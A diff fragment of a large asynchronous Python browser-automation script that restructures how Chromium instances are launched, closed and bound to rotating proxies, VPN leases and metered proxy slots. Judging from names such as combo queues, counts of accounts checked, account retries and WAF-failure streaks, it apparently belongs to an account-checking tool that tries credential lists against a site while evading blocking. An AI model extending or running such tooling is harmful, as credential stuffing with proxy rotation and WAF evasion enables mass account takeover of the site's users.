+                                                    with contextlib.suppress(asyncio.TimeoutError, Exception):
+                                                        await asyncio.wait_for(browser_state['zero_evt'].wait(), timeout=5.0)
+                                                cur_browser = await ensure_browser(force_relaunch=True, stale_browser=cur_browser)
+                                            finally:
+                                                if browser_state is not None:
+                                                    browser_state['gate'].set()
                                         if await _open_ready_ctx(max_tries=(2 if is_metered_slot else 3), rotate_ip=True):
                                             continue
                                     finally:
@@ -9247,28 +9427,31 @@ async def async_main():
                     need = True
             if need:
                 if cur is not None:
-                    meta_pid, meta_pw = _BROWSER_META.pop(cur, (None, None))
-                    try:
-                        await asyncio.wait_for(cur.close(), timeout=5.0)
-                    except Exception:
-                        pass
-                    if meta_pid:
-                        _cleanup_cdp_proc(meta_pid)
-                        _kill_pid_tree(meta_pid)
-                        _driver_pids.discard(meta_pid)
-                        if _driver_pid == meta_pid:
-                            _driver_pid = None
-                    elif len(browser_slots) == 1:
-                        _kill_driver_tree()
-                    if meta_pw is not None:
+                    if cur in _BROWSER_META:
+                        await _close_cdp_browser(cur)
+                    else:
+                        meta_pid, meta_pw = _BROWSER_META.pop(cur, (None, None))
                         try:
-                            await asyncio.wait_for(meta_pw.stop(), timeout=3.0)
+                            await asyncio.wait_for(cur.close(), timeout=5.0)
                         except Exception:
                             pass
-                        if meta_pw in _pw_instances:
-                            _pw_instances.remove(meta_pw)
-                        if _pw_instance is meta_pw:
-                            _pw_instance = None
+                        if meta_pid:
+                            _cleanup_cdp_proc(meta_pid)
+                            _kill_pid_tree(meta_pid)
+                            _driver_pids.discard(meta_pid)
+                            if _driver_pid == meta_pid:
+                                _driver_pid = None
+                        elif len(browser_slots) == 1:
+                            _kill_driver_tree()
+                        if meta_pw is not None:
+                            try:
+                                await asyncio.wait_for(meta_pw.stop(), timeout=3.0)
+                            except Exception:
+                                pass
+                            if meta_pw in _pw_instances:
+                                _pw_instances.remove(meta_pw)
+                            if _pw_instance is meta_pw:
+                                _pw_instance = None
                     slot['browser'] = None
                 if force_relaunch:
                     await asyncio.sleep(1.5)
@@ -9525,8 +9708,11 @@ async def async_main():
             num_browsers = 1
         while len(browser_slots) < num_browsers:
             browser_slots.append({'browser': None, 'lock': asyncio.Lock(), 'state': _new_bstate()})
+        cdp_per_worker = _is_cdp_non_incognito_browser(browser_slots[0]['browser'])
         async def _launch_extra_browsers():
             nonlocal num_browsers
+            if cdp_per_worker:
+                return
             if num_browsers > 1:
                 extra_res = await asyncio.gather(*(ensure_browser_slot(si) for si in range(1, num_browsers)), return_exceptions=True)
                 ok_slots = [browser_slots[0]] + [browser_slots[1 + idx] for idx, r in enumerate(extra_res) if not isinstance(r, BaseException) and r is not None]
@@ -9634,6 +9820,10 @@ async def async_main():
         else:
             await _launch_extra_browsers()
 
+        if cdp_per_worker and browser_slots[0]['browser'] is not None:
+            # Startup probe browser was launched unproxied; release it cleanly so each worker launches proxy-bound non-incognito Chrome.
+            await _close_cdp_browser(browser_slots[0]['browser'])
+            browser_slots[0]['browser'] = None
         _PROXY_FAILS.clear()
         _PROXY_WAF_STREAK.clear()
         stats['total'] = len(queue)
@@ -9771,22 +9961,23 @@ async def async_main():
                 w_pool = [p for p in live_pool if not _is_metered_slot_url(p)] or ([p_info] if p_info else live_pool)
             else:
                 w_pool = live_pool
-            w_tabs = 1 if w_is_metered else tabs_per_ctx
+            w_tabs = min(2, tabs_per_ctx) if (w_is_metered and tabs_per_ctx > 1) else (1 if w_is_metered else tabs_per_ctx)
             async def _ensure_slot(force_relaunch: bool = False, stale_browser=None):
                 return await ensure_browser_slot(b_idx, force_relaunch=force_relaunch, stale_browser=stale_browser)
             while (combo_q.pending > 0) and not (wave_limit and _checked_plus_pending() >= wave_limit) and not (vpn_coord and vpn_coord.ovpn_failed) and not _VPNPOOL_CFG.get('api_lease_dead'):
                 started_at = time.time()
                 checked_start = _checked_plus_pending()
                 try:
-                    cur_b = await _ensure_slot(force_relaunch=(fail_count >= 6 and b_slot['state']['active'] == 0))
+                    cur_b = None if cdp_per_worker else await _ensure_slot(force_relaunch=(fail_count >= 6 and b_slot['state']['active'] == 0))
                     await run_worker(
                         wid, queue, combo_q, cur_b, dm, p_info, w_pool,
                         ensure_browser=_ensure_slot, browser_state=b_slot['state'],
                         acct_retries=acct_retries, wave_limit=wave_limit, wave_idx=wave_idx,
                         vpn_coord=vpn_coord, valid_lookup_q=valid_lookup_q,
                         tabs_per_ctx=w_tabs,
-                        shared_browser=(len(browser_slots) < spawn_w or w_tabs > 1),
+                        shared_browser=(((not cdp_per_worker) and len(browser_slots) < spawn_w) or w_tabs > 1),
                         err_retry_map=pass_err_map,
+                        cdp_non_incognito=cdp_per_worker,
                     )
                     if combo_q.pending <= 0 or (wave_limit and _checked_plus_pending() >= wave_limit) or (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
                         break  # wave finished / all items processed
@@ -9896,19 +10087,20 @@ async def async_main():
                 else:
                     p_out(f"\n{c(CYAN)}[*] Full wave #{wave_idx} refresh ({stats['checked']:,} accounts): restarting all workers & Chromium...{W}")
                 gc.collect()
-                for _rw in range(3):
-                    try:
-                        await asyncio.gather(*(ensure_browser_slot(_si, force_relaunch=True, stale_browser=browser_slots[_si]['browser']) for _si in range(len(browser_slots))))
-                        break
-                    except Exception as r_ex:
-                        if _rw == 2:
-                            aborted_on_errors = True
-                            if not _TUI_ACTIVE:
-                                p_out(f"{c(RED)}[!] Failed browser refresh wave #{wave_idx}: {r_ex}{W}")
+                if not cdp_per_worker:
+                    for _rw in range(3):
+                        try:
+                            await asyncio.gather(*(ensure_browser_slot(_si, force_relaunch=True, stale_browser=browser_slots[_si]['browser']) for _si in range(len(browser_slots))))
                             break
-                        await asyncio.sleep(10.0 * (_rw + 1))
-                if aborted_on_errors:
-                    break
+                        except Exception as r_ex:
+                            if _rw == 2:
+                                aborted_on_errors = True
+                                if not _TUI_ACTIVE:
+                                    p_out(f"{c(RED)}[!] Failed browser refresh wave #{wave_idx}: {r_ex}{W}")
+                                break
+                            await asyncio.sleep(10.0 * (_rw + 1))
+                    if aborted_on_errors:
+                        break
                 for _sl in browser_slots:
                     _sl['state']['born_ctx'] = stats['proxy_ctx']
                     _sl['state']['born_chk'] = stats['checked']
@@ -9965,6 +10157,11 @@ async def async_main():
         if _METER_PROXY is not None:
             try:
                 await _METER_PROXY.stop()
+            except BaseException:
+                pass
+        if _PROXY_BRIDGE is not None:
+            try:
+                await _PROXY_BRIDGE.stop()
             except BaseException:
                 pass
         if _pending_w:
